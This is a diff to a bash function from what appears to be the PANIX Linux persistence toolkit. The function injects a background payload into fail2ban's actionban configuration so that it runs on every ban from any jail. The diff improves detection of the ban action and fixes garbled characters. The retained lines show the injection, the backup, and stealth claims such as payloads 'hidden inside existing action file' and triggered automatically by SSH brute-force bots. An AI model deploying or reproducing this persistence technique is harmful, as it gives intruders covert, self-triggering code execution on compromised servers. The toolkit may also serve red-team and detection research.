@@ -237,8 +237,13 @@ PAYLOAD_EOF
 
 	# Method 1: ask fail2ban directly (most reliable)
 	if command -v fail2ban-client &>/dev/null; then
-		# Try to get the default banaction
-		banaction=$(fail2ban-client get sshd action 2>/dev/null | grep -oE 'iptables-\S+|nftables-\S+|firewallcmd-\S+' | head -1)
+		for jail in sshd ssh; do
+			banaction=$(fail2ban-client get "$jail" banaction 2>/dev/null | tr -d '[:space:]')
+			[[ -n "$banaction" ]] && break
+		done
+		if [[ -z "$banaction" ]]; then
+			banaction=$(fail2ban-client get defaults banaction 2>/dev/null | tr -d '[:space:]')
+		fi
 	fi
 
 	# Method 2: parse config files
@@ -293,11 +298,11 @@ PAYLOAD_EOF
 	# then our payload forks in the background.
 
 	if grep -q "# PANIX" "$banaction_file" 2>/dev/null; then
-		echo "[!] Already injected into $banaction_file ΓÇö skipping."
+		echo "[!] Already injected into $banaction_file - skipping."
 	else
 		# Backup the original
 		cp -p "$banaction_file" "${banaction_file}.panix.bak"
-		echo "[*] Backed up $banaction_file ΓåÆ ${banaction_file}.panix.bak"
+		echo "[*] Backed up $banaction_file -> ${banaction_file}.panix.bak"
 
 		# Find the actionban line and append our payload as a continuation line.
 		# The continuation line must be indented (fail2ban uses configparser).
@@ -336,7 +341,7 @@ PAYLOAD_EOF
             (nohup setsid ${payload_script} </dev/null >/dev/null 2>&1 &) 2>/dev/null # PANIX" "$banaction_file"
 
 		echo "[+] Injected payload into actionban in: $banaction_file"
-		echo "    ΓåÆ Fires on EVERY ban from ANY jail using '${banaction}'."
+		echo "    -> Fires on EVERY ban from ANY jail using '${banaction}'."
 	fi
 
 	# ================================================================
@@ -351,7 +356,7 @@ PAYLOAD_EOF
 		active_jails=$(fail2ban-client status 2>/dev/null | grep "Jail list:" | sed 's/.*Jail list:\s*//' | tr ',' '\n' | tr -d ' ')
 		if [[ -n "$active_jails" ]]; then
 			echo "[+] Active jails: $(echo "$active_jails" | tr '\n' ', ' | sed 's/,$//')"
-			echo "    ΓåÆ ALL of them now fire our payload on every ban."
+			echo "    -> ALL of them now fire our payload on every ban."
 		fi
 	else
 		echo "[!] Warning: fail2ban is not running."
@@ -383,7 +388,7 @@ PAYLOAD_EOF
 	echo "    Internet-facing servers get constant SSH brute-force from bots,"
 	echo "    so the payload fires regularly WITHOUT attacker interaction."
 	echo ""
-	echo "[*] Trigger: automatic (any ban event in ANY jail ΓÇö sshd, apache, etc.)"
+	echo "[*] Trigger: automatic (any ban event in ANY jail - sshd, apache, etc.)"
 	echo ""
 	echo "[*] Manual trigger for testing (use any existing jail):"
 	echo "    sudo fail2ban-client set sshd banip 1.2.3.4"
@@ -410,6 +415,6 @@ PAYLOAD_EOF
 	echo "    - Payload injected into the actionban of '${banaction}' action"
 	echo "    - Every ban from ANY jail using this banaction fires our payload"
 	echo "    - Original ban action (iptables/nftables) runs first, then ours"
-	echo "    - No new files in jail.d/ ΓÇö hidden inside existing action file"
+	echo "    - No new files in jail.d/ - hidden inside existing action file"
 	echo "    - Backup at: ${banaction_file}.panix.bak"
 }
